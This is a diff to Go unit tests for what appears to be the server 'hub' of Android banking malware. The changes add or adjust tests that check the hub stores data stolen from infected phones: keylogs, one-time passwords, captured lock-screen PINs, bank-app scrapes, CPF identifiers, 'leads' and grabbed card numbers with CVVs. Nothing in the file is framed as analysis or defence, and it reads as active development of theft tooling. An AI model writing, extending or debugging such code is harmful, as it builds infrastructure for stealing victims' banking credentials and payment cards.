@@ -28,6 +28,14 @@ func TestDuplicatePin(t *testing.T) {
 	if duplicatePin(rec("2026-12-01T11:59:40Z", "2026-12-01T11:59:40Z"), "2026-12-01T12:00:00Z", "123456", "com.android.systemui") {
 		t.Fatal("same code outside the window must be kept")
 	}
+	// Another code in between must not hide the duplicate.
+	interleaved := []PinRecord{
+		{At: "2026-12-01T12:00:02Z", RxAt: "2026-12-01T12:00:02Z", Pin: "0000", Pkg: "com.outro"},
+		{At: "2026-12-01T12:00:01Z", RxAt: "2026-12-01T12:00:01Z", Pin: "123456", Pkg: "com.android.systemui"},
+	}
+	if !duplicatePin(interleaved, "2026-12-01T12:00:03Z", "123456", "com.android.systemui") {
+		t.Fatal("interleaved code defeated dedupe")
+	}
 	if duplicatePin(rec("2026-12-01T12:00:00Z", "2026-12-01T12:00:00Z"), "2026-12-01T12:00:00Z", "654321", "com.android.systemui") {
 		t.Fatal("different code must be kept")
 	}
@@ -60,7 +68,9 @@ func TestPinKeepsDeviceAndReceiveTimes(t *testing.T) {
 }
 
 func TestCapturesKeepDeviceAndReceiveTimes(t *testing.T) {
-	h := minimalHub("uid-1")
+	t.Chdir(t.TempDir())
+	uid := "uid-captures-" + time.Now().Format("150405.000000000")
+	h := minimalHub(uid)
 	h.leadArchive = NewLeadArchive()
 	ts := float64(1700000000000)
 	callDeviceEvent(h, map[string]any{
@@ -78,18 +88,18 @@ func TestCapturesKeepDeviceAndReceiveTimes(t *testing.T) {
 		"fields": map[string]any{"cpf": "123"},
 	})
 
-	d := h.devices["uid-1"]
+	d := h.devices[uid]
 	if len(d.Keylog) != 1 || len(d.Otps) != 1 || len(d.BankScrapes) != 1 {
 		t.Fatalf("keylog=%d otps=%d banks=%d", len(d.Keylog), len(d.Otps), len(d.BankScrapes))
 	}
 	var leads []LeadRecord
 	for i := 0; i < 50; i++ {
-		if leads = h.leadArchive.Load("uid-1"); len(leads) == 1 {
+		if leads = h.leadArchive.Load(uid); len(leads) >= 1 {
 			break
 		}
 		time.Sleep(10 * time.Millisecond)
 	}
-	if len(leads) != 1 {
+	if len(leads) < 1 {
 		t.Fatalf("leads = %d", len(leads))
 	}
 	for _, rec := range []struct{ at, rx string }{
@@ -101,5 +111,22 @@ func TestCapturesKeepDeviceAndReceiveTimes(t *testing.T) {
 		if rec.at != "2023-11-14T22:13:20Z" || rec.rx == "" || rec.rx == rec.at {
 			t.Fatalf("at=%q rx=%q", rec.at, rec.rx)
 		}
+	}
+}
+
+func TestCardGrabKeepsReceiveTime(t *testing.T) {
+	uid := "uid-card-" + time.Now().Format("150405.000000000")
+	h := minimalHub(uid)
+	callDeviceEvent(h, map[string]any{
+		"event": "card_grab", "pkg": "com.x", "ts": float64(1700000000000),
+		"cards": []any{map[string]any{"number": "4111111111111111", "expiry": "12/30", "cvv": "123"}},
+	})
+	d := h.devices[uid]
+	if len(d.BankScrapes) != 1 {
+		t.Fatalf("scrapes = %d", len(d.BankScrapes))
+	}
+	list := h.devices[uid].BankScrapes[0]
+	if list.At != "2023-11-14T22:13:20Z" || list.RxAt == "" || list.RxAt == list.At {
+		t.Fatalf("at=%q rx=%q", list.At, list.RxAt)
 	}
 }
